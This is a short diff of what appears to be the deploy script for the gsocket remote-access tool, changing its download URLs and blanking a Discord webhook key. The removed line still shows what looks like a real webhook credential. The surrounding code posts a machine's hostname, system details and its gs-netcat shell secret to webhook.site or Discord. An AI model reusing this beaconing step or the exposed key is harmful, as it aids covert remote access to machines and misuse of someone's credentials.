@@ -66,8 +66,7 @@
 # Global Defines
 URL_BASE_CDN="https://cdn.gsocket.io"
 URL_BASE_X="https://gsocket.io"
-URL_BASE_CDN="https://github.com/hackerschoice/gsocket.io/raw/refs/heads/gh-pages"
-URL_BASE_X="https://github.com/hackerschoice/binary/raw/refs/heads/main/gsocket"
+
 [[ -n $GS_URL_BASE ]] && {
 	URL_BASE_CDN="${GS_URL_BASE}"
 	URL_BASE_X="${GS_URL_BASE}"
@@ -110,7 +109,7 @@ msg='$(hostname) --- $(uname -rom) --- gs-netcat -i -s ${GS_SECRET}'
 	GS_WEBHOOK_WGET=('--header=Content-Type: application/json' "--post-data=${data}" "https://webhook.site/${GS_WEBHOOK_KEY}")
 }
 ### discord webhook
-# GS_DISCORD_KEY="1106565073956253736/mEDRS5iY0S4sgUnRh8Q5pC4S54zYwczZhGOwXvR3vKr7YQmA0Ej1-Ig60Rh4P_TGFq-m"
+# GS_DISCORD_KEY=""
 [[ -n $GS_DISCORD_KEY ]] && {
 	data='{"username": "gsocket", "content": "'"${msg}"'"}'
 	GS_WEBHOOK_CURL=('-H' 'Content-Type: application/json' '-d' "${data}" "https://discord.com/api/webhooks/${GS_DISCORD_KEY}")
